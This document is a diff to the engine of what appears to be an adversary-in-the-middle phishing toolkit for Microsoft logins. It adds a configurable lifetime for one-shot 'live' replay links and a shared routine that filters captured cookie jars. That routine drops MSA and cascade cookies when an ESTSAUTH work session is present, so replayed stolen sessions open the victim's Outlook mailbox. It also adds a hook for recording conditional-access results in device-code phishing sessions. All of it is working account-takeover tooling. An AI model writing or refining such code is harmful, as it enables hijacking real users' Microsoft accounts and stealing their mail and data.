@@ -149,6 +149,10 @@ class Engine extends EventEmitter {
       // can firewall it; 0 = ephemeral for local/lab runs.
       port: this.livePort,
       bind: this.bindAddress,
+      // How long a minted one-shot live link stays usable. 2 min is tight when
+      // the operator has to switch to an incognito window; AITM_LIVE_TTL_MS
+      // overrides (e.g. 600000 for 10 min).
+      ttlMs: Number(process.env.AITM_LIVE_TTL_MS) || undefined,
       // Serve the injector from the base domain over TLS so the planted cookies
       // land on a host that actually owns them (see LiveSessionStore).
       host: this.baseDomain,
@@ -463,7 +467,10 @@ class Engine extends EventEmitter {
     throw new Error(`unknown export format: ${format}`);
   }
 
-  async openLiveSession(id) {
+  // Prepare everything a replay needs (cookies re-scoped to the current apex,
+  // stale/cascade/MSA leftovers stripped, OIDC markers ensured, target resolved).
+  // Shared by the browser-tab live link and the isolated session browser.
+  buildLiveContext(id) {
     const session = this.db.getSession(id);
     if (!session) throw new Error(`unknown session: ${id}`);
     const latest = this.db.latestCookies(id);
@@ -486,6 +493,16 @@ class Engine extends EventEmitter {
     if (session.phishlet === 'microsoft') {
       const cascade = /^(Cascade\.|Ohp|ASLBSA|CAS_PROGRAM|SSRUserType|OH\.RNG|CS$)|\.AspNetCore\./;
       for (let i = cookies.length - 1; i >= 0; i--) if (cascade.test(cookies[i].name)) cookies.splice(i, 1);
+    }
+    // A merged/consumer capture can carry MSA cookies (`MSPAuth`, `MSPProf`,
+    // `PPLState`, `JSHP/JSH`, `ANON`, `WLSSC`, `NAP`, `MSCC`, `OParams*`,
+    // `SDIDC`, `__Host-MSAAUTHP`) alongside the AAD `ESTSAUTH`. OWA then takes
+    // the MSA-only cascade path and lands on the marketing page. When the jar is
+    // a WORK (AAD) session - i.e. it has `ESTSAUTH` - drop the MSA leftovers so
+    // it settles on the captured account instead of a previous MSA login.
+    if (session.phishlet === 'microsoft' && cookies.some((c) => /^ESTSAUTH/.test(c.name))) {
+      const msa = /^(MSP|PPLState$|JSHP?$|ANON$|WLSSC$|NAP$|MSCC$|OParams|SDIDC$|__Host-MSAAUTHP$|Cascade\.)/;
+      for (let i = cookies.length - 1; i >= 0; i--) if (msa.test(cookies[i].name)) cookies.splice(i, 1);
     }
     // The modern OWA app picks its auth path from the presence of two cookies:
     // with `OIDC`/`OWAAppIdType` it runs the OIDC/common silent flow (which works
@@ -516,11 +533,16 @@ class Engine extends EventEmitter {
     // settles at once.
     const target = this.liveTarget(session.phishlet) || { host: primary, path: '/' };
     const targetUrl = `https://${target.host}${port}${target.path}${target.path.includes('?') ? '&' : '?'}l=${lure}`;
+    return { session, cookies, target, targetUrl, cookieCount: latest.cookies.length };
+  }
+
+  async openLiveSession(id) {
+    const { cookies, target, targetUrl, cookieCount } = this.buildLiveContext(id);
     const token = this.live.register({ cookies, targetUrl, phishHost: target.host });
     const url = this.live.url(token);
     this.emit('log', { type: 'open-live', sessionId: id, url, target: targetUrl });
     await this.openExternal(url);
-    return { url, target: targetUrl, cookieCount: latest.cookies.length, expiresInMs: this.live.ttlMs };
+    return { url, target: targetUrl, cookieCount, expiresInMs: this.live.ttlMs };
   }
 
   // Resolve a phishlet's `live_target` (an ORIGIN url like
@@ -639,6 +661,11 @@ class Engine extends EventEmitter {
   dcCancel(sessionId) {
     this.devicecode.cancel(sessionId);
     return this.devicecode.listSessions();
+  }
+
+  // Operator-recorded CA verdict (device-state blocks never reach the poll).
+  dcMarkCa(sessionId, subtype, raw) {
+    return this.devicecode.markCa(sessionId, subtype, raw);
   }
 
   dcDetail(sessionId) {
